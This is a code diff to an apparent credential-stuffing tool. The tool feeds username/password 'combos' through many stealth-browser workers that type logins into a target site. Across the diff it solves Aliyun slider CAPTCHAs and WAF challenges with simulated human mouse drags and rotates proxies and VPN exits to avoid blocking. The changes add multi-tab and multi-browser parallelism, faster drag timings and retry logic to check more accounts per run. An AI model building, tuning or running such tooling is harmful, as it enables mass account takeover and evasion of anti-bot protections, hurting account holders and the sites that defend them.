@@ -28,6 +28,7 @@ import sys
 import threading
 import time
 import unicodedata
+import weakref
 import zlib
 # ponytail: unshadow stdlib http for urllib.request, then restore script dir so info.py imports
 _script_dir = os.path.dirname(os.path.abspath(__file__))
@@ -43,8 +44,47 @@ if _popped_cwd:
 
 # Global emergency PID tracker to prevent zombie processes (Cross-platform: Windows/Linux/Termux)
 _driver_pid = None
+_driver_pids: set[int] = set()
 _pw_instance = None
+_pw_instances: list = []
 _lookup_exec = None
+_BROWSER_MOUSE_LOCKS: "weakref.WeakKeyDictionary[object, asyncio.Lock]" = weakref.WeakKeyDictionary()
+_BROWSER_META: "weakref.WeakKeyDictionary[object, tuple]" = weakref.WeakKeyDictionary()
+_LAUNCH_LOCK: asyncio.Lock | None = None
+_ACTIVE_TABS = 1
+_FAST_HUMAN_CONFIG = {
+    'mouse_time_base': 42,
+    'mouse_time_per_bit': 16,
+    'mouse_overshoot_chance': 0.05,
+    'click_aim_delay_button': (12, 25),
+    'click_hold_button': (12, 25),
+    'idle_between_actions': False,
+}
+
+def _get_browser_mouse_lock(browser) -> asyncio.Lock:
+    if browser is None:
+        return asyncio.Lock()
+    lk = _BROWSER_MOUSE_LOCKS.get(browser)
+    if lk is None:
+        lk = asyncio.Lock()
+        try:
+            _BROWSER_MOUSE_LOCKS[browser] = lk
+        except TypeError:
+            pass
+    return lk
+
+def _calc_browser_count(workers: int, avail_mb: float = 0.0, no_swap: bool = False) -> int:
+    """Compute safe multi-browser Chromium process count (~3 workers/browser, RAM-bounded)."""
+    w = max(1, int(workers))
+    if w <= 2 or _PLAT.get('is_android') or _PLAT.get('is_termux_native'):
+        return 1
+    want = max(1, (w + 2) // 3)
+    if avail_mb > 0:
+        reserve = 700.0 if no_swap else 500.0
+        extra_mb = max(0.0, avail_mb - reserve - w * 140.0)
+        ram_cap = 1 + int(extra_mb / 280.0)
+        want = min(want, max(1, ram_cap))
+    return max(1, min(6, want, w))
 
 CLOAKBROWSER_LICENSE_KEY_DEFAULT = ""
 os.environ["CLOAKBROWSER_CACHE_DIR"] = os.environ.get("CLOAKBROWSER_OLD_CACHE_DIR") or os.path.join(_script_dir, ".cloak_old_cache")
@@ -254,11 +294,15 @@ def _kill_pid_tree(pid: int | None):
         pass
 
 def _kill_driver_tree():
-    """Terminate tracked driver/browser PID tree without touching active OpenVPN."""
+    """Terminate all tracked driver/browser PID trees without touching active OpenVPN."""
     global _driver_pid
-    pid = _driver_pid
+    pids = set(_driver_pids)
+    if _driver_pid:
+        pids.add(_driver_pid)
     _driver_pid = None
-    _kill_pid_tree(pid)
+    _driver_pids.clear()
+    for pid in pids:
+        _kill_pid_tree(pid)
 
 def _kill_ovpn_tree():
     """Emergency-kill tracked OpenVPN PID tree on process exit."""
@@ -976,11 +1020,12 @@ def render_dashboard(force: bool = False):
         st_txt = f"{c(GREEN)}{D_DOT} ACTIVE{W}"
 
     w_live, w_tot = stats['workers'], stats.get('workers_total', stats['workers'])
-    streams = w_live * (2 if TWO_TAB else 1)
+    _tabs_show = max(1, _ACTIVE_TABS if _ACTIVE_TABS > 1 else (2 if TWO_TAB else 1))
+    streams = w_live * _tabs_show
     q_str = _fmt_bytes(stats['bytes_used'])
     bw_kbps = stats['bytes_used'] / max(now_t - stats['start'], 1.0) / 1024.0
     bw_txt = f"{c(GOLD)}{q_str}{W} {c(GRAY)}({bw_kbps:.1f} KB/s){W}"
-    mode_tag = f"{'2-Tab' if TWO_TAB else '1-Tab'} {'Proxy' if PROXY_ENABLED else 'VPN'}"
+    mode_tag = f"{_tabs_show}-Tab {'Proxy' if PROXY_ENABLED else 'VPN'}"
 
     out_lines = [f"{c(BC)}{BT}{BH * (W_OUT - 2)}{BTR}{W}"]
 
@@ -2222,20 +2267,26 @@ async def _touch(cdp, etype, x, y, keep=False):
     pts = [] if keep else [{"x": float(x), "y": float(y), "radiusX": 6, "radiusY": 6, "force": 1, "id": 1}]
     await cdp.send("Input.dispatchTouchEvent", {"type": etype, "touchPoints": pts})
 
-async def _human_drag(page, ctx, sx, sy, dist):
+async def _human_drag(page, ctx, sx, sy, dist, fast: bool = True):
     try:
         if not (_PLAT['is_android'] or _PLAT['is_termux_native']):
-            # ponytail: CloakBrowser humanize=True requires 1-2 mouse waypoints (many micro-steps or CDP touch trigger F001)
             R = lambda a, b: a + random.random() * (b - a)
+            if fast and not _USING_STEALTH_PATCH:
+                # ponytail: CloakBrowser humanize=True + _FAST_HUMAN_CONFIG generates curved Bezier motion in one move (~0.45s)
+                await page.mouse.move(sx + R(-1.5, 1.5), sy + R(-1.5, 1.5))
+                await page.mouse.down()
+                await page.mouse.move(sx + dist, sy + R(-0.8, 0.8))
+                await page.mouse.up()
+                return True
             await page.mouse.move(sx + R(-2.0, 2.0), sy + R(-2.0, 2.0))
-            await asyncio.sleep(R(0.06, 0.12))
+            await asyncio.sleep(R(0.03, 0.06))
             await page.mouse.down()
-            await asyncio.sleep(R(0.06, 0.12))
+            await asyncio.sleep(R(0.03, 0.06))
             mid_frac = R(0.40, 0.65)
             await page.mouse.move(sx + dist * mid_frac, sy + R(-1.5, 1.5))
-            await asyncio.sleep(R(0.04, 0.08))
+            await asyncio.sleep(R(0.02, 0.05))
             await page.mouse.move(sx + dist, sy + R(-0.8, 0.8))
-            await asyncio.sleep(R(0.06, 0.11))
+            await asyncio.sleep(R(0.03, 0.06))
             await page.mouse.up()
             return True
         # ponytail: reuse single CDP session per page so 1000+ slider solves don't leak zombie CDP sessions
@@ -2290,10 +2341,10 @@ async def _human_drag(page, ctx, sx, sy, dist):
         dbg(f"drag err: {e}")
         return False
 
-async def solve_waf(page, ctx) -> bool:
+async def solve_waf(page, ctx, drag_lock: asyncio.Lock | None = None, bring_front: bool = False) -> bool:
     t0 = time.monotonic()
     try:
-        return await _solve_waf_impl(page, ctx)
+        return await _solve_waf_impl(page, ctx, drag_lock=drag_lock, bring_front=bring_front)
     finally:
         _PERF.record_stall('waf', time.monotonic() - t0)
 
@@ -2343,7 +2394,7 @@ _SLIDER_STATE_JS = """() => {
     return { vis, failed: txt.includes('Verification failed') };
 }"""
 
-async def _solve_waf_impl(page, ctx) -> bool:
+async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, bring_front: bool = False) -> bool:
     try:
         st0 = await page.evaluate(_SLIDER_STATE_JS)
         has = bool(st0 and st0.get('vis'))
@@ -2353,15 +2404,15 @@ async def _solve_waf_impl(page, ctx) -> bool:
         return True
 
     box = None
-    _mount_waits = (0.06, 0.06, 0.08, 0.1, 0.12, 0.15)
-    for _mi in range(28):  # up to ~4.7s for Aliyun slider to mount
+    _mount_waits = (0.05, 0.05, 0.07, 0.09, 0.12, 0.15)
+    for _mi in range(42):  # up to ~7.5s for cold Aliyun slider to mount
         try:
             box = await page.evaluate(_SLIDER_BOX_JS)
         except Exception:
             box = None
         if box:
             break
-        await asyncio.sleep(_mount_waits[_mi] if _mi < len(_mount_waits) else 0.2)
+        await asyncio.sleep(_mount_waits[_mi] if _mi < len(_mount_waits) else 0.18)
     if not box:
         return False
 
@@ -2416,10 +2467,33 @@ async def _solve_waf_impl(page, ctx) -> bool:
             attempt_gen[0] = _try_idx
             verdict_q.clear()
             verdict_evt.clear()
-            sx = box["x"] + box["w"] / 2
-            sy = box["y"] + box["h"] / 2
-            variant_dist = int(box.get("mt", 185) * mult)
-            if not await _human_drag(page, ctx, sx, sy, variant_dist):
+            async def _do_drag():
+                nonlocal box
+                if bring_front:
+                    try:
+                        await page.bring_to_front()
+                    except Exception:
+                        pass
+                    try:
+                        box = await page.evaluate(_SLIDER_BOX_JS) or box
+                    except Exception:
+                        pass
+                sx = box["x"] + box["w"] / 2
+                sy = box["y"] + box["h"] / 2
+                variant_dist = int(box.get("mt", 185) * mult)
+                if _try_idx == 0:
+                    return await _human_drag(page, ctx, sx, sy, variant_dist)
+                try:
+                    return await _human_drag(page, ctx, sx, sy, variant_dist, fast=False)
+                except TypeError:
+                    return await _human_drag(page, ctx, sx, sy, variant_dist)
+
+            if drag_lock is not None:
+                async with drag_lock:
+                    drag_ok = await _do_drag()
+            else:
+                drag_ok = await _do_drag()
+            if not drag_ok:
                 mult = 0.96
                 continue
             still = True
@@ -2439,7 +2513,7 @@ async def _solve_waf_impl(page, ctx) -> bool:
                     break
                 if vcode == 'T001' and not t001_seen:
                     t001_seen = True
-                    _poll_end = min(_poll_end, time.monotonic() + 0.6)
+                    _poll_end = min(_poll_end, time.monotonic() + 0.15)
                 try:
                     st_now = await page.evaluate(_SLIDER_STATE_JS)
                     still = bool(st_now and st_now.get('vis'))
@@ -3705,6 +3779,13 @@ class VpnCoordinator:
 
 # ── Smart Browser Launcher (CloakBrowser Keyless / Termux / System Chromium) ─
 async def launch_browser_smart(headless=True, humanize=True):
+    global _LAUNCH_LOCK
+    if _LAUNCH_LOCK is None:
+        _LAUNCH_LOCK = asyncio.Lock()
+    async with _LAUNCH_LOCK:
+        return await _launch_browser_smart_locked(headless=headless, humanize=humanize)
+
+async def _launch_browser_smart_locked(headless=True, humanize=True):
     global _driver_pid, _pw_instance, _USING_STEALTH_PATCH
     is_root = (os.name != 'nt' and hasattr(os, 'geteuid') and os.geteuid() == 0)
     _bg_kill_args = [
@@ -3755,15 +3836,23 @@ async def launch_browser_smart(headless=True, humanize=True):
                 if _try == 0:
                     from cloakbrowser.download import ensure_binary as _ensure_cb_binary
                     await asyncio.to_thread(_ensure_cb_binary, license_key=lic_key or None)
-                b = await asyncio.wait_for(
-                    launch_async(headless=headless, humanize=humanize, args=_bg_kill_args, license_key=lic_key or None),
-                    timeout=30.0,
-                )
+                _cb_kw = {'headless': headless, 'humanize': humanize, 'args': _bg_kill_args, 'license_key': lic_key or None}
+                if humanize:
+                    _cb_kw['human_config'] = _FAST_HUMAN_CONFIG
+                try:
+                    b = await asyncio.wait_for(launch_async(**_cb_kw), timeout=30.0)
+                except TypeError:
+                    _cb_kw.pop('human_config', None)
+                    b = await asyncio.wait_for(launch_async(**_cb_kw), timeout=30.0)
                 _USING_STEALTH_PATCH = False
                 mode_lbl = "Pro" if lic_key else "Free (0.6.5 keyless)"
                 if not _TUI_ACTIVE: p_out(f"{c(GREEN)}[*] CloakBrowser {mode_lbl} [{_PLAT['tag']}] ready ✓{W}")
                 try:
-                    _driver_pid = b._impl_obj._connection._transport._proc.pid
+                    _bp = b._impl_obj._connection._transport._proc.pid
+                    _driver_pid = _bp
+                    if _bp:
+                        _driver_pids.add(_bp)
+                        _BROWSER_META[b] = (_bp, None)
                 except Exception:
                     pass
                 return b
@@ -3794,8 +3883,10 @@ async def launch_browser_smart(headless=True, humanize=True):
     from playwright.async_api import async_playwright
     pw = await async_playwright().start()
     _pw_instance = pw
+    _local_pw_pid = None
     try:
-        _driver_pid = pw._impl_obj._connection._transport._proc.pid
+        _local_pw_pid = pw._impl_obj._connection._transport._proc.pid
+        _driver_pid = _local_pw_pid
     except Exception:
         pass
     sys_bin = _find_system_chromium()
@@ -3803,8 +3894,10 @@ async def launch_browser_smart(headless=True, humanize=True):
         try:
             await asyncio.wait_for(pw.stop(), timeout=3.0)
         except BaseException:
-            _kill_driver_tree()
-        _driver_pid = None
+            if _local_pw_pid:
+                _kill_pid_tree(_local_pw_pid)
+        if _driver_pid == _local_pw_pid:
+            _driver_pid = None
         _pw_instance = None
         raise RuntimeError("Termux-Native requires chromium: run 'pkg update && pkg install chromium' (or use proot-distro ubuntu)")
     try:
@@ -3820,8 +3913,13 @@ async def launch_browser_smart(headless=True, humanize=True):
         if not _TUI_ACTIVE:
             lbl = os.path.basename(sys_bin) if sys_bin else "Playwright Chromium"
             p_out(f"{c(GOLD)}[*] {lbl} [{_PLAT['tag']}] active (VPN stealth patch){W}")
+        _pw_instances.append(pw)
         try:
-            _driver_pid = b._impl_obj._connection._transport._proc.pid
+            _bp = b._impl_obj._connection._transport._proc.pid
+            _driver_pid = _bp
+            if _bp:
+                _driver_pids.add(_bp)
+            _BROWSER_META[b] = (_bp, pw)
         except Exception:
             pass
         return b
@@ -3829,13 +3927,16 @@ async def launch_browser_smart(headless=True, humanize=True):
         try:
             await asyncio.wait_for(pw.stop(), timeout=3.0)
         except BaseException:
-            _kill_driver_tree()
-        _driver_pid = None
+            if _local_pw_pid:
+                _kill_pid_tree(_local_pw_pid)
+        if _driver_pid == _local_pw_pid:
+            _driver_pid = None
         _pw_instance = None
         raise
 
 # ── Core Browser Login via Manual Form Typing ────────────────────────────────
-async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, waf_lock: asyncio.Lock | None = None) -> tuple[str, dict]:
+async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, waf_lock: asyncio.Lock | None = None,
+                               drag_lock: asyncio.Lock | None = None, bring_front: bool = False) -> tuple[str, dict]:
     """Submit form and capture login response using Direct Vue Bridge + Fallback Natural Typing."""
     api_result = {"json": None, "raw": None, "had_waf": False, "waf_html": False, "proxy_err": False, "proxy_407": False}
     resp_event = asyncio.Event()
@@ -3981,11 +4082,8 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             try:
                 await page.wait_for_selector('input[type="password"]', timeout=3500)
             except Exception:
-                if waf_lock is not None:
-                    async with waf_lock:
-                        ok_w = await solve_waf(page, ctx)
-                else:
-                    ok_w = await solve_waf(page, ctx)
+                _eff_drag_lock = drag_lock or waf_lock
+                ok_w = await solve_waf(page, ctx, drag_lock=_eff_drag_lock, bring_front=bring_front)
                 if not ok_w or LOGIN_PAGE.split('?', 1)[0] not in (page.url or ''):
                     await page.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
                 try:
@@ -4082,7 +4180,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     try:
                         await page.wait_for_selector(
                             '#aliyunCaptcha-sliding-slider, .btn_slide, [id*="sliding-slider"]',
-                            state='visible', timeout=(4500 if api_result["waf_html"] else 2000)
+                            state='visible', timeout=(8500 if api_result["waf_html"] else 2500)
                         )
                     except Exception:
                         pass
@@ -4097,11 +4195,8 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 req_sent.clear()
                 resp_event.clear()
                 api_result["had_waf"] = False
-                if waf_lock is not None:
-                    async with waf_lock:
-                        ok_waf = await solve_waf(page, ctx)
-                else:
-                    ok_waf = await solve_waf(page, ctx)
+                _eff_drag_lock = drag_lock or waf_lock
+                ok_waf = await solve_waf(page, ctx, drag_lock=_eff_drag_lock, bring_front=bring_front)
                 if not ok_waf:
                     break
                 # Check NEW response that may have arrived during solve_waf
@@ -4222,7 +4317,7 @@ _PROXY_LOAD: dict[str, int] = {}
 
 def _calc_multi_vpn_slots(workers: int) -> int:
     w = max(1, int(workers))
-    return min(45, (w * 3 + 1) // 2)
+    return min(48, (w * 3 + 1) // 2)
 _LEASED_PROXIES_MEM: list[str] = []
 _GW_DIRECT_OPENER = urllib.request.build_opener(urllib.request.ProxyHandler({}))
 _VPNPOOL_CFG: dict = {
@@ -4625,15 +4720,16 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                      browser, dm, base_proxy_info=None, proxy_pool=None,
                      ensure_browser=None, browser_state=None, acct_retries=None,
                      wave_limit: int = 0, wave_idx: int = 0, vpn_coord=None,
-                     valid_lookup_q: asyncio.Queue | None = None):
+                     valid_lookup_q: asyncio.Queue | None = None,
+                     tabs_per_ctx: int = 0, shared_browser: bool = True):
     """
-    1/2-tab worker per browser context with Direct Vue Bridge + Aliyun slider solver.
+    1/2/3-tab worker per browser context with Direct Vue Bridge + Aliyun slider solver.
     """
     if wave_limit and _checked_plus_pending() >= wave_limit:
         return
+    n_tabs           = max(1, min(3, int(tabs_per_ctx or (2 if TWO_TAB else 1))))
     ctx              = None
-    page             = None
-    page2            = None
+    pages: list      = [None] * n_tabs
     cur_browser      = browser
     pool             = proxy_pool or ([base_proxy_info] if base_proxy_info else [])
     pool_idx         = (wid + wave_idx * 7) % max(len(pool), 1)
@@ -4668,17 +4764,20 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 pass
 
     async def _close_ctx():
-        nonlocal ctx, page, page2, slider_cleared, ctx_counted, held_proxy_srv, ctx_waf_hits
+        nonlocal ctx, slider_cleared, ctx_counted, held_proxy_srv, ctx_waf_hits
         try:
-            for p in (page2, page):
-                await _cleanup_page(p, close_page=False)
+            for ti in range(len(pages) - 1, -1, -1):
+                await _cleanup_page(pages[ti], close_page=False)
+                pages[ti] = None
             if ctx:
                 try:
                     await asyncio.wait_for(ctx.close(), timeout=5.0)
                 except Exception:
                     pass
         finally:
-            ctx = page = page2 = None
+            ctx = None
+            for ti in range(len(pages)):
+                pages[ti] = None
             slider_cleared = False
             ctx_waf_hits = 0
             if held_proxy_srv:
@@ -4723,7 +4822,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
 
     async def open_context_and_page(max_attempts: int = 4, rotate_ip: bool = False) -> bool:
         """Open a new context on sticky proxy + navigate to login page."""
-        nonlocal worker_epoch, ctx_vpn_epoch, ctx, page, page2, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv
+        nonlocal worker_epoch, ctx_vpn_epoch, ctx, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv
         if wave_limit and _checked_plus_pending() >= wave_limit:
             return False
         if rotate_ip:
@@ -4921,8 +5020,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 )
                 stats['proxy_ctx'] += 1
                 ctx_vpn_epoch = vpn_coord.epoch if vpn_coord else 0
-                page = await ctx.new_page()
-                await _attach_page(page)
+                pages[0] = await ctx.new_page()
+                await _attach_page(pages[0])
                 _ctx_dt = time.monotonic() - t_ctx0
                 if _ctx_dt >= 4.0:
                     _PERF.record_stall('proxy', _ctx_dt)
@@ -4979,32 +5078,36 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         return False
 
     async def ensure_slider_cleared() -> bool:
-        """Ensure Aliyun slider is solved once per context, then open Tab 2 pipelining."""
-        nonlocal slider_cleared, page2
+        """Ensure Aliyun slider is solved once per context, then open Tab 2/3 pipelining."""
+        nonlocal slider_cleared
         if slider_cleared:
             return True
+        p0 = pages[0]
+        if p0 is None:
+            return False
+        _mlk = _get_browser_mouse_lock(cur_browser)
         try:
-            await page.wait_for_selector('input[type="password"], #aliyunCaptcha-sliding-slider, .btn_slide, #waf_nc_block', timeout=4500)
+            await p0.wait_for_selector('input[type="password"], #aliyunCaptcha-sliding-slider, .btn_slide, #waf_nc_block', timeout=8000)
         except Exception:
             pass
         try:
-            await page.wait_for_selector('input[type="password"]', timeout=400)
+            await p0.wait_for_selector('input[type="password"]', timeout=400)
         except Exception:
-            if not await solve_waf(page, ctx):
+            if not await solve_waf(p0, ctx, drag_lock=_mlk, bring_front=(shared_browser or n_tabs > 1)):
                 return False
             try:
-                await page.wait_for_selector('input[type="password"]', timeout=3500)
+                await p0.wait_for_selector('input[type="password"]', timeout=4000)
             except Exception:
                 return False
 
         try:
-            has_slider = await page.evaluate("""() => {
+            has_slider = await p0.evaluate("""() => {
                 const v = el => !!(el && el.getBoundingClientRect().width > 0 && getComputedStyle(el).display !== 'none' && getComputedStyle(el).visibility !== 'hidden');
                 const s = document.getElementById('aliyunCaptcha-sliding-slider') || document.querySelector('.btn_slide') || document.querySelector('[id*="sliding-slider"]');
                 const b = document.getElementById('waf_nc_block') || document.getElementById('WAF_NC_WRAPPER');
                 return v(s) || v(b);
             }""")
-            if has_slider and not await solve_waf(page, ctx):
+            if has_slider and not await solve_waf(p0, ctx, drag_lock=_mlk, bring_front=(shared_browser or n_tabs > 1)):
                 return False
         except Exception:
             return False
@@ -5069,7 +5172,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
     ACCOUNTS_PER_CTX = 120  # ponytail: reuse solved session longer to cut ~230KB/ctx cloudauth+captcha cost; raise/lower if WAF rate shifts
 
     async def _recover_ctx(local_gen: int, reason: str):
-        nonlocal ctx_gen, ctx_accts, ctx_waf_hits, slider_cleared, recovering, page2
+        nonlocal ctx_gen, ctx_accts, ctx_waf_hits, slider_cleared, recovering
         t_rec = time.monotonic()
         async with ctx_cond:
             while recovering:
@@ -5077,7 +5180,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             # Another tab already rotated/refreshed this context; skip duplicate work
             if local_gen != ctx_gen:
                 _PERF.record_stall('lock', time.monotonic() - t_rec)
-                return page is not None
+                return pages[0] is not None
             ctx_gen += 1
             recovering = True
             still_busy = False
@@ -5091,28 +5194,42 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             if reason != 'waf_refresh' or still_busy:
                 ctx_accts = 0
                 ctx_waf_hits = 0
-            if reason == 'waf_refresh' and not still_busy and page is not None:
+            if reason == 'waf_refresh' and not still_busy and pages[0] is not None:
                 try:
-                    await page.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
+                    await pages[0].goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
                     slider_cleared = False
                     if await ensure_slider_cleared():
-                        if page2 is not None:
-                            try:
-                                await page2.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
-                            except Exception:
-                                await _cleanup_page(page2, close_page=True)
-                                page2 = None
+                        for ti in range(1, len(pages)):
+                            if pages[ti] is not None:
+                                try:
+                                    await pages[ti].goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
+                                except Exception:
+                                    await _cleanup_page(pages[ti], close_page=True)
+                                    pages[ti] = None
                         return True
                 except Exception:
                     pass
-            return await _open_ready_ctx(max_tries=3, rotate_ip=True)
+            if await _open_ready_ctx(max_tries=3, rotate_ip=True):
+                return True
+            if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
+                return False
+            if wave_limit and _checked_plus_pending() >= wave_limit:
+                return False
+            if cur_proxy_info:
+                _maybe_rotate_vpnpool_slot(cur_proxy_info)
+            await asyncio.sleep(2.0)
+            if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
+                return False
+            if wave_limit and _checked_plus_pending() >= wave_limit:
+                return False
+            return await _open_ready_ctx(max_tries=4, rotate_ip=True)
         finally:
             async with ctx_cond:
                 recovering = False
                 ctx_cond.notify_all()
 
     async def _tab_loop(tab_idx: int):
-        nonlocal page2, ctx_accts, inflight_tabs, tab0_done, cur_browser, ctx_gen, recovering
+        nonlocal ctx_accts, inflight_tabs, tab0_done, cur_browser, ctx_gen, recovering
         p2_miss = 0
         try:
           while True:
@@ -5153,20 +5270,20 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         await vpn_coord.ensure_ovpn_alive(browser_state, stats)
                     need_recover_gen = None
                     p_tab = None
-                    can_create_p2 = False
+                    can_create_tab = False
                     my_gen = ctx_gen
                     async with ctx_cond:
                         while recovering:
                             await ctx_cond.wait()
-                        if page is None or ctx is None or (vpn_coord is not None and ctx_vpn_epoch != vpn_coord.epoch):
+                        if pages[0] is None or ctx is None or (vpn_coord is not None and ctx_vpn_epoch != vpn_coord.epoch):
                             need_recover_gen = ctx_gen
                         else:
-                            p_tab = page if tab_idx == 0 else page2
+                            p_tab = pages[tab_idx]
                             if p_tab is not None:
                                 my_gen = ctx_gen
                                 inflight_tabs += 1
-                            elif tab_idx == 1 and slider_cleared and (ctx_accts >= 1 or tab0_done) and not (wave_limit and _checked_plus_pending() >= wave_limit):
-                                can_create_p2 = True
+                            elif tab_idx > 0 and slider_cleared and (ctx_accts >= 1 or stats['checked'] >= 1 or tab0_done) and not (wave_limit and _checked_plus_pending() >= wave_limit):
+                                can_create_tab = True
                                 my_gen = ctx_gen
                                 inflight_tabs += 1
 
@@ -5189,25 +5306,25 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         continue
 
                     if p_tab is None:
-                        if can_create_p2:
-                            new_p2 = None
+                        if can_create_tab:
+                            new_pt = None
                             try:
                                 if ctx is not None and my_gen == ctx_gen:
-                                    new_p2 = await ctx.new_page()
-                                    await _attach_page(new_p2)
+                                    new_pt = await ctx.new_page()
+                                    await _attach_page(new_pt)
                                     if my_gen == ctx_gen and ctx is not None:
-                                        page2 = new_p2
+                                        pages[tab_idx] = new_pt
                                         p2_miss = 0
-                                        new_p2 = None
+                                        new_pt = None
                             except Exception:
-                                page2 = None
+                                pages[tab_idx] = None
                             finally:
-                                if new_p2 is not None:
-                                    await _cleanup_page(new_p2, close_page=True)
+                                if new_pt is not None:
+                                    await _cleanup_page(new_pt, close_page=True)
                                 async with ctx_cond:
                                     inflight_tabs = max(0, inflight_tabs - 1)
                                     ctx_cond.notify_all()
-                            if page2 is not None:
+                            if pages[tab_idx] is not None:
                                 continue
                         if wave_limit and _checked_plus_pending() >= wave_limit:
                             combo_q.put_nowait((u, pw))
@@ -5215,8 +5332,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             combo_q.task_done()
                             done_item = True
                             break
-                        if tab_idx == 1 and ctx is not None and slider_cleared and ctx_accts < 1 and not tab0_done:
-                            await asyncio.sleep(0.3)
+                        if tab_idx > 0 and ctx is not None and slider_cleared and ctx_accts < 1 and stats['checked'] < 1 and not tab0_done:
+                            await asyncio.sleep(0.25)
                             continue
                         p2_miss += 1
                         if p2_miss > 10:
@@ -5239,7 +5356,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             if tab0_done or (wave_limit and _checked_plus_pending() >= wave_limit):
                                 return
                             break
-                        await asyncio.sleep(0.5)
+                        await asyncio.sleep(0.35)
                         continue
 
                     p2_miss = 0
@@ -5250,7 +5367,11 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             raise RuntimeError("OpenVPN rotation failed - stopping worker to protect IP")
                         if _VPNPOOL_CFG.get('api_lease_dead'):
                             raise RuntimeError("ufasproxy lease expired/closed - stopping worker")
-                        kind, res_data = await do_login_via_browser(p_tab, ctx, u, pw, wid, waf_lock=waf_lock)
+                        _mlk = _get_browser_mouse_lock(cur_browser)
+                        kind, res_data = await do_login_via_browser(
+                            p_tab, ctx, u, pw, wid, waf_lock=waf_lock,
+                            drag_lock=_mlk, bring_front=(shared_browser or n_tabs > 1),
+                        )
                     except Exception as ex:
                         kind, res_data = 'ERR', {'message': str(ex)[:60]}
                     finally:
@@ -5484,15 +5605,26 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 lambda: (combo_q.pending <= 0) or bool(wave_limit and _checked_plus_pending() >= wave_limit) or bool(vpn_coord and vpn_coord.ovpn_failed) or bool(_VPNPOOL_CFG.get('api_lease_dead')),
             ):
                 return
-        if not await _open_ready_ctx(max_tries=4):
+        _boot_ok = await _open_ready_ctx(max_tries=4)
+        if not _boot_ok:
+            for _bw_try in range(3):
+                if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
+                    return
+                if wave_limit and _checked_plus_pending() >= wave_limit:
+                    return
+                await asyncio.sleep(2.0 * (_bw_try + 1))
+                _boot_ok = await _open_ready_ctx(max_tries=4, rotate_ip=True)
+                if _boot_ok:
+                    break
+        if not _boot_ok:
             if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                 return
             if not _TUI_ACTIVE: p_out(f"{c(RED)}[!] Worker {wid} failed startup, retrying...{W}")
             if combo_q.pending > 0:
                 raise RuntimeError(f"w{wid}_startup_failed")
             return
-        tab_tasks = [asyncio.create_task(_tab_loop(0))] + ([asyncio.create_task(_tab_loop(1))] if TWO_TAB else [])
-        # Run Tab 0 and Tab 1 independently without waiting for the slower tab in each pair
+        tab_tasks = [asyncio.create_task(_tab_loop(ti)) for ti in range(n_tabs)]
+        # Run tabs independently without waiting for the slower tab in each context
         await asyncio.gather(*tab_tasks)
     except asyncio.CancelledError:
         for t in tab_tasks:
@@ -5787,8 +5919,8 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
 
     slow_host = t1_js >= 240.0 or last_steal >= 8.0 or no_swap
     headroom_max = min(safe_cap, best_n + (1 if (safe_cap > best_n and slow_host) else (2 if safe_cap > best_n else 0)))
-    # 2-tab only when CPU is fast and RAM has headroom
-    two_t = bool(choose_two_tab and best_n <= 4 and t1_js <= 175.0 and last_steal < 4.0 and avail_mb >= 1200)
+    # Multi-tab (2-tab) overlaps ~90% network wait whenever CPU/RAM has headroom (safe via per-browser drag lock)
+    two_t = bool(choose_two_tab and t1_js <= 200.0 and last_steal < 6.0 and avail_mb >= 1400)
     steal_str = f" steal:{last_steal:.0f}%" if last_steal >= 1.0 else ""
     tier = "slow/oversub" if (t1_js >= 250.0 or last_steal >= 10.0) else ("medium" if t1_js >= 175.0 else "fast")
     swap_str = " no-swap" if no_swap else ""
@@ -5827,6 +5959,8 @@ async def async_main():
     pa.add_argument('--license-key', type=str, default='')
     pa.add_argument('--two-tab', dest='two_tab', action='store_true', default=None)
     pa.add_argument('--no-two-tab', dest='two_tab', action='store_false', default=None)
+    pa.add_argument('--tabs', type=int, default=0, help='Tabs per context (1-3, 0=auto/follow --two-tab)')
+    pa.add_argument('--browsers', type=int, default=0, help='Chromium browser processes for sharding (0=auto, 1-8)')
     pa.add_argument('--ascii', action='store_true', help='Force pure ASCII UI (no Unicode box drawing)')
     pa.add_argument('--status-json', type=str, default='', help='Write periodic progress & Smart Controller snapshot to JSON file')
     pa.add_argument('--induk-host', type=str, default='', help='Induk VPS hostname/IP for non-tunnel bypass route')
@@ -5983,6 +6117,9 @@ async def async_main():
